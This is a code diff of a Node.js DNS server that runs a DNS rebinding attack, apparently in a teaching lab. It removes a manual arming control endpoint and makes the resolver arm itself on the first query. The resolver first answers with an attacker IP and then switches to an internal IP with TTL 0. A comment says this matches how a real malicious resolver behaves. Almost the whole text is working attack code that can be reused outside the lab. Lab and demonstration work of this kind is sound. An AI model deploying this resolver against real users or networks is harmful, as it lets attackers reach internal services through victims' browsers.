@@ -6,28 +6,24 @@
  * This is the core of the attack. It is authoritative for `rebind.lab` and
  * answers with a TTL of 0, so the client is told never to cache the record.
  *
- * Rebind model: "arm on load" (deterministic and repeatable for a live demo).
+ * Rebind model: "auto-arm on first query" (no out-of-band control needed, which
+ * is also how a real malicious resolver behaves).
  *
- *   - DEFAULT (unarmed): `rebind.lab` -> ATTACKER IP.
- *       So loading/reloading the page always lands on the attacker page.
- *   - The attacker page, once loaded, calls the control endpoint POST /arm.
- *     That records `armedAt = now`.
- *   - For the first REBIND_AFTER seconds after arming  -> ATTACKER IP
- *       (the exploit starts polling the same-origin URL).
- *   - Then for INTERNAL_HOLD seconds                   -> INTERNAL IP
+ *   - The first A query for `rebind.lab` starts the clock (armedAt = now) and is
+ *     answered with the ATTACKER IP, so the lure page + exploit load.
+ *   - For the first REBIND_AFTER seconds  -> ATTACKER IP
+ *       (the exploit polls the same-origin URL; it still sees the attacker).
+ *   - Then for INTERNAL_HOLD seconds      -> INTERNAL IP
  *       (the "rebind": same-origin fetches now hit the internal service).
- *   - After that it auto-resets to unarmed -> ATTACKER IP, ready for the next
- *     run. Just reload the page to run the demo again.
+ *   - After that it auto-resets, so the very next query starts a fresh cycle.
+ *     Just reload the page to run the attack again.
  *
- * A tiny HTTP control server (port 8053, lab-internal only) exposes /arm,
- * /disarm and /status. The attacker web server calls /arm server-side.
- *
- * Everything that is NOT a lab name is forwarded to a real upstream resolver so
- * the victim container keeps normal connectivity.
+ * Every answer has TTL 0, so the browser is told never to cache it. Everything
+ * that is NOT a lab name is forwarded to a real upstream resolver so the victim
+ * container keeps normal connectivity.
  */
 
 const dns2 = require('dns2');
-const http = require('http');
 const { Packet } = dns2;
 
 const REBIND_HOST = (process.env.REBIND_HOST || 'rebind.lab').toLowerCase();
@@ -36,7 +32,6 @@ const INTERNAL_IP = process.env.INTERNAL_IP || '10.88.0.20';
 const COLLECTOR_IP = process.env.COLLECTOR_IP || '10.88.0.11';
 const REBIND_AFTER = parseInt(process.env.REBIND_AFTER_SECONDS || '5', 10);
 const INTERNAL_HOLD = parseInt(process.env.INTERNAL_HOLD_SECONDS || '12', 10);
-const CONTROL_PORT = parseInt(process.env.CONTROL_PORT || '8053', 10);
 const UPSTREAM_DNS = process.env.UPSTREAM_DNS || '1.1.1.1';
 
 // Stable helper names, always resolving to the same container.
@@ -47,14 +42,13 @@ const STATIC_RECORDS = {
 };
 
 // ---- rebind state ------------------------------------------------------------
-let armedAt = 0; // epoch seconds when the attacker page armed the rebind
+let armedAt = 0; // epoch seconds when the current rebind cycle started
 
 function now() {
   return Date.now() / 1000;
 }
 
 function currentPhase() {
-  if (!armedAt) return 'ATTACKER';
   const elapsed = now() - armedAt;
   if (elapsed < REBIND_AFTER) return 'ATTACKER';
   if (elapsed < REBIND_AFTER + INTERNAL_HOLD) return 'INTERNAL';
@@ -96,6 +90,11 @@ const server = dns2.createServer({
     }
 
     if (name === REBIND_HOST && type === Packet.TYPE.A) {
+      // Auto-arm: the first query of a cycle starts the clock.
+      if (!armedAt) {
+        armedAt = now();
+        log(`AUTO-ARM — ${REBIND_HOST} will flip to internal after ${REBIND_AFTER}s`);
+      }
       const phase = currentPhase();
       const ip = phase === 'ATTACKER' ? ATTACKER_IP : INTERNAL_IP;
       response.answers.push({
@@ -135,31 +134,3 @@ server.on('listening', () => {
 });
 server.on('error', (err) => log(`dns error: ${err.message}`));
 server.listen({ udp: { port: 53, address: '0.0.0.0', type: 'udp4' } });
-
-// ---- HTTP control server -----------------------------------------------------
-http
-  .createServer((req, res) => {
-    res.setHeader('Access-Control-Allow-Origin', '*');
-    if (req.method === 'POST' && req.url === '/arm') {
-      armedAt = now();
-      log('ARMED — rebind will flip to internal after the delay');
-      res.writeHead(200, { 'content-type': 'application/json' });
-      return res.end(JSON.stringify({ armed: true, rebindAfter: REBIND_AFTER }));
-    }
-    if (req.method === 'POST' && req.url === '/disarm') {
-      armedAt = 0;
-      res.writeHead(200, { 'content-type': 'application/json' });
-      return res.end(JSON.stringify({ armed: false }));
-    }
-    res.writeHead(200, { 'content-type': 'application/json' });
-    return res.end(
-      JSON.stringify({
-        phase: currentPhase(),
-        armedAt,
-        now: now(),
-        rebindAfter: REBIND_AFTER,
-        internalHold: INTERNAL_HOLD,
-      }),
-    );
-  })
-  .listen(CONTROL_PORT, '0.0.0.0', () => log(`control HTTP server on :${CONTROL_PORT}`));
